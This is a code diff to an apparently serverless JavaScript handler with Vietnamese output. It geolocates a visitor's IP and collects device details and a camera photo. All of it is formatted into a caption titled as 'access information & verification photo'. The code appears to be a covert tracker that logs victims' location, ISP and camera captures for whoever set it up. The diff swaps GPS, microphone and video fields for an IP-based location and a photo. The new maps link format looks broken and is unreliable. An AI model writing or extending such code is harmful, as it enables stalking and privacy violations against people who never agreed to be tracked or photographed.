@@ -14,12 +14,15 @@ export default async function handler(req) {
     const geoRes = await fetch(`https://freeipapi.com/api/json/${userIP}`);
     const geo = await geoRes.json();
 
+    const lat = geo.latitude || "0";
+    const lon = geo.longitude || "0";
+    const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${geo.countryName || "Unknown"}`;
+
     // 2. NHẬN DỮ LIỆU TỪ CLIENT
     const contentType = req.headers.get("content-type") || "";
     let clientData = {};
     let formData = null;
-    let gpsLat = 0;
-    let gpsLon = 0;
+
     if (contentType.includes("multipart/form-data")) {
       formData = await req.formData();
       clientData = JSON.parse(formData.get("clientInfo") || "{}");
@@ -44,19 +47,10 @@ export default async function handler(req) {
         },
       );
     }
-    const finalLat = gpsLat !== 0 ? gpsLat : ipLat;
-    const finalLon = gpsLon !== 0 ? gpsLon : ipLon;
-    const lat = finalLat || 0;
-    const lon = finalLon || 0;
-    
-    const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${geo.countryName || "Unknown"}`;
 
-    const googleMapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
-    const googleMapsShort = `https://maps.google.com/?q=${lat},${lon}`;
-    const googleMapsEmbed = `https://www.google.com/maps/embed?pb=!1m14!1m12!1m3!1d1000!2d${lon}!3d${lat}!2m3!1f0!2f0!3f0!3m2!1i1024!2i768!4f13.1!5e0!3m2!1svi!2s!4v${Date.now()}`;
-
+    // 4. TẠO CAPTION KHI CÓ ẢNH
     const finalCaption = `
-📡 [THÔNG TIN TRUY CẬP & VIDEO XÁC THỰC]
+📡 [THÔNG TIN TRUY CẬP & ẢNH XÁC THỰC]
 
 🕒 Thời gian: ${clientData.time || new Date().toLocaleString("vi-VN")}
 📱 Thiết bị: ${clientData.device || "Unknown"}
@@ -64,22 +58,11 @@ export default async function handler(req) {
 🌍 IP dân cư: ${userIP}
 🏢 ISP: ${geo.asName || "VNNIC"}
 🏙️ Địa chỉ: ${address}
-
-📍 Vĩ độ (GPS): ${gpsLat !== 0 ? gpsLat : 'Không có'}
-📍 Kinh độ (GPS): ${gpsLon !== 0 ? gpsLon : 'Không có'}
-📍 Vĩ độ (IP): ${ipLat || 0}
-📍 Kinh độ (IP): ${ipLon || 0}
-📍 Vĩ độ (Sử dụng): ${lat}
-📍 Kinh độ (Sử dụng): ${lon}
-🎯 Độ chính xác GPS: ${clientData.accuracy || 'Không có'}m
-
-🗺️ Google Maps: ${googleMapsLink}
-📍 Google Maps (Short): ${googleMapsShort}
-📌 Google Maps Embed: ${googleMapsEmbed}
-
-🎙️ Microphone: ${clientData.microphone || '❌ Không có quyền'}
-🎥 Video trước: ${hasFront ? '✅ Có' : '❌ Không'}
-🎥 Video sau: ${hasBack ? '✅ Có' : '❌ Không'}
+🌎 Quốc gia: ${geo.countryName || "Việt Nam"}
+📍 Vĩ độ: ${lat}
+📍 Kinh độ: ${lon}
+📌 Google Maps: http://googleusercontent.com/maps.google.com/${lat},${lon}
+📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
 
 ⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.
 `.trim();
